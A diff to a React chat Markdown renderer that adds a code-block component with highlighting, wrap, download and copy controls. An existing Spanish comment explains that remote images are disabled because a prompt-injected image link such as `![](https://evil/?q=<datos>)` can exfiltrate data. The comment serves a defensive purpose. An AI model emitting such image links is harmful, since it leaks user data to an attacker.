@@ -1,5 +1,70 @@
 import Markdown, { type Components } from "react-markdown"
 import remarkGfm from "remark-gfm"
+import { DownloadIcon, FileCodeIcon, WrapTextIcon } from "lucide-react"
+import { isValidElement, useState } from "react"
+
+import { useHighlightedCode } from "@/core/hooks/use-highlighted-code"
+import { Button } from "@/core/ui/button"
+import {
+  CodeBlock,
+  CodeBlockActions,
+  CodeBlockContent,
+  CodeBlockCopyButton,
+  CodeBlockHeader,
+  CodeBlockLine,
+  CodeBlockTitle,
+} from "@/core/ui/code-block"
+
+function download(code: string, filename: string) {
+  const url = URL.createObjectURL(new Blob([code], { type: "text/plain" }))
+  const link = document.createElement("a")
+  link.href = url
+  link.download = filename
+  link.click()
+  URL.revokeObjectURL(url)
+}
+
+// Fence del chat: lenguaje como título, wrap/descargar/copiar, números de línea y highlight.
+function ChatCode({ code, language }: { code: string; language: string }) {
+  const [wrap, setWrap] = useState(false)
+  const lines = useHighlightedCode(code, language)
+  return (
+    <CodeBlock size="sm">
+      <CodeBlockHeader>
+        <CodeBlockTitle>
+          <FileCodeIcon />
+          {language || "texto"}
+        </CodeBlockTitle>
+        <CodeBlockActions>
+          <Button
+            variant="ghost"
+            size="icon-xs"
+            aria-label="Ajustar líneas"
+            aria-pressed={wrap}
+            className="aria-pressed:text-foreground"
+            onClick={() => setWrap(!wrap)}
+          >
+            <WrapTextIcon />
+          </Button>
+          <Button
+            variant="ghost"
+            size="icon-xs"
+            aria-label="Descargar"
+            onClick={() => download(code, `codigo.${language || "txt"}`)}
+          >
+            <DownloadIcon />
+          </Button>
+          <CodeBlockCopyButton value={code} />
+        </CodeBlockActions>
+      </CodeBlockHeader>
+      <CodeBlockContent wrap={wrap} lineNumbers>
+        {lines.map((line, i) => (
+          <CodeBlockLine key={i}>{line}</CodeBlockLine>
+        ))}
+      </CodeBlockContent>
+    </CodeBlock>
+  )
+}
 
 // Markdown del chat SIN imágenes remotas: una imagen que carga sola es un canal de exfiltración
 // por prompt injection (`![](https://evil/?q=<datos>)`). La URL se muestra como texto inerte.
@@ -15,6 +80,18 @@ const components: Components = {
       {label}
     </a>
   ),
+  // react-markdown manda <pre><code class="language-x">texto</code></pre>: se desarma el <code>.
+  pre: ({ children }) => {
+    const props = isValidElement<{ children?: unknown; className?: string }>(children)
+      ? children.props
+      : {}
+    return (
+      <ChatCode
+        code={String(props.children ?? "")}
+        language={/language-(\S+)/.exec(props.className ?? "")?.[1] ?? ""}
+      />
+    )
+  },
   // Tabla ancha scrollea dentro de su caja, no rompe el ancho del panel.
   table: ({ children }) => (
     <div className="overflow-x-auto">
